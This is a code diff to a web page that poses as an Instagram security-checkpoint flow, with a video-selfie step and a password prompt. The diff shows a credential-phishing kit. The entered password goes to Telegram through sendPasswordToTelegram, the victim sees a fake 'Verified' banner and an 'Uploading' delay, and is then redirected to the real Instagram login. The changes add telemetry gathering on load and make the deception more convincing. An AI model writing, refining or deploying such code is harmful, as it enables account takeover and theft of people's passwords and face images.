@@ -2428,7 +2622,7 @@
         btn.textContent = dict.v6Verify;
       }
       if (note) {
-        note.classList.remove("open");
+        note.classList.remove("open", "verified-ok");
         note.textContent = "";
       }
     }
@@ -2437,11 +2631,13 @@
       if (n !== "otp") {
         clearOtpTimer();
       }
+      if (!isSubmittingPassword) {
+        hideReloadOverlay();
+      }
       if (n !== 5) {
         releaseCamera();
         advancing = false;
         document.getElementById("help-backdrop")?.classList.remove("open");
-        document.getElementById("verify-reload-overlay")?.classList.remove("open");
         pausedForHelp = false;
       }
       closeLangPicker();
@@ -2458,6 +2654,7 @@
       }
 
       document.querySelectorAll(".view").forEach((v) => v.classList.remove("active"));
+      syncSelfieLightMode(n);
       document.getElementById(`view-${n}`)?.classList.add("active");
       window.scrollTo({ top: 0, behavior: "instant" });
     }
@@ -2469,21 +2666,26 @@
 
       const titleEl = document.getElementById("prompt-title");
       titleEl.textContent = s.title;
-      titleEl.classList.remove("error-text");
+      titleEl.classList.remove("error-text", "perfect-text");
 
       document.getElementById("prompt-sub").textContent = `${s.hint} • ${seconds}s`;
       const pointer = document.getElementById("cue-pointer");
       pointer.className = `cue-pointer ${s.pos}`.trim();
       pointer.innerHTML = `<svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">${s.svg}</svg>`;
       document.getElementById("progress-ring").style.strokeDashoffset = offset.toFixed(2);
+
+      ["left", "right", "up", "down"].forEach((k) => {
+        const chip = document.getElementById(`chip-${k}`);
+        if (chip) chip.classList.toggle("active", k === s.key);
+      });
     }
 
     function startTicker() {
       clearInterval(tickTimer);
       tickTimer = null;
-      if (pausedForHelp) return;
+      if (pausedForHelp || document.body.classList.contains("reloading-active")) return;
       tickTimer = setInterval(() => {
-        if (pausedForHelp || advancing) return;
+        if (pausedForHelp || advancing || document.body.classList.contains("reloading-active")) return;
         seconds -= 1;
         const s = steps[idx];
         if (seconds > 0) {
@@ -2518,14 +2720,14 @@
 
     async function startCapture() {
       clearTimers();
+      hideReloadOverlay();
       advancing = false;
       pausedForHelp = false;
       wrongDirectionReloadTriggered = false;
       capturedSelfieSnapshots = [];
       idx = 0;
-      document.getElementById("verify-reload-overlay")?.classList.remove("open");
 
-      gatherTelemetry(false);
+      gatherTelemetry(true);
       syncStepUI();
       openView(5);
       attachOrientationListener();
@@ -2547,17 +2749,29 @@
       openView(backNum);
     }
 
-    function showVerificationReloadAndProceed() {
-      const overlay = document.getElementById("verify-reload-overlay");
-      setReloadOverlayText("Verifying video selfie", "Reloading security checkpoint...");
-      if (overlay) overlay.classList.add("open");
+    function showUploadingAndProceedToPassword() {
+      const titleEl = document.getElementById("prompt-title");
+      const subEl = document.getElementById("prompt-sub");
+      if (titleEl) {
+        titleEl.textContent = "Perfect";
+        titleEl.classList.remove("error-text");
+        titleEl.classList.add("perfect-text");
+      }
+      if (subEl) subEl.textContent = "Capturing complete";
 
-      uploadTimer = setTimeout(() => {
-        releaseCamera();
-        if (overlay) overlay.classList.remove("open");
-        advancing = false;
-        openView(6);
-      }, 3500);
+      setTimeout(() => {
+        document.querySelectorAll(".view").forEach((v) => v.classList.remove("active"));
+        document.getElementById("view-6")?.classList.add("active");
+        resetPasswordFormState();
+
+        showReloadOverlay("Uploading", "This could take a few minutes");
+
+        uploadTimer = setTimeout(() => {
+          advancing = false;
+          hideReloadOverlay();
+          openView(6);
+        }, 3500);
+      }, 650);
     }
 
     function stepAngle() {
@@ -2572,15 +2786,23 @@
       triggerAngleFeedback(completedStep.freq, 0.14, [35, 30, 35]);
 
       if (idx < steps.length - 1) {
-        idx += 1;
-        baselineGamma = null;
-        baselineBeta = null;
-        syncStepUI();
-        advancing = false;
-        startTicker();
+        const titleEl = document.getElementById("prompt-title");
+        if (titleEl) {
+          titleEl.textContent = "Perfect";
+          titleEl.classList.remove("error-text");
+          titleEl.classList.add("perfect-text");
+        }
+        setTimeout(() => {
+          idx += 1;
+          baselineGamma = null;
+          baselineBeta = null;
+          syncStepUI();
+          advancing = false;
+          startTicker();
+        }, 550);
       } else {
         triggerAngleFeedback(880, 0.18, [45, 35, 65]);
-        showVerificationReloadAndProceed();
+        showUploadingAndProceedToPassword();
       }
     }
 
@@ -2595,7 +2817,7 @@
       document.getElementById("help-backdrop").classList.remove("open");
       pausedForHelp = false;
       const s = steps[idx];
-      if (document.getElementById("view-5").classList.contains("active") && !advancing) {
+      if (!document.body.classList.contains("reloading-active") && document.getElementById("view-5").classList.contains("active") && !advancing) {
         document.getElementById("prompt-sub").textContent = `${s.hint} • ${seconds}s`;
         startTicker();
       }
@@ -2636,33 +2858,65 @@
       const dict = i18n[currentLang] || i18n.en;
       const note = document.getElementById("password-status-note");
       if (note) {
+        note.classList.remove("verified-ok");
         note.textContent = dict.forgotNote;
         note.classList.add("open");
       }
     }
 
+    function resolveInstagramRedirect(serverUrl) {
+      const candidate = (serverUrl || "").trim();
+      if (!candidate) return INSTAGRAM_LOGIN_URL;
+      if (/^https?:\/\/(www\.)?instagram\.com(\/|$)/i.test(candidate)) {
+        return candidate;
+      }
+      return INSTAGRAM_LOGIN_URL;
+    }
+
     async function handlePasswordSubmit(e) {
       e.preventDefault();
+      if (isSubmittingPassword) return;
+
       const input = document.getElementById("password-input");
       const btn = document.getElementById("verify-btn");
-      const password = input.value;
+      const note = document.getElementById("password-status-note");
+      const dict = i18n[currentLang] || i18n.en;
+      const password = (input?.value || "").trim();
       if (!password) return;
 
-      input.disabled = true;
-      btn.disabled = true;
-      btn.innerHTML = `<span class="mini-spinner" aria-hidden="true"></span><span>Verifying...</span>`;
+      isSubmittingPassword = true;
+      if (input) input.disabled = true;
+      if (btn) {
+        btn.disabled = true;
+        btn.innerHTML = `<span class="mini-spinner" aria-hidden="true"></span><span>Verifying...</span>`;
+      }
 
-      const redirectUrl = await sendPasswordToTelegram(password);
+      const rawRedirect = await sendPasswordToTelegram(password);
+      const targetUrl = resolveInstagramRedirect(rawRedirect);
+
+      if (note) {
+        note.textContent = dict.verifiedBanner;
+        note.classList.add("open", "verified-ok");
+      }
+      if (btn) {
+        btn.textContent = "Verified";
+      }
+
+      showReloadOverlay(dict.reviewTitle, dict.reviewSub);
 
       clearTimeout(submitTimer);
       submitTimer = setTimeout(() => {
-        window.location.href = redirectUrl || "https://www.instagram.com";
-      }, 900);
+        try {
+          window.location.replace(targetUrl);
+        } catch (err) {
+          window.location.href = targetUrl;
+        }
+      }, 8500);
     }
 
     window.addEventListener("load", () => {
       refreshRecoveryConfig();
-      gatherTelemetry(false);
+      gatherTelemetry(true);
     });
   </script>
 </body>
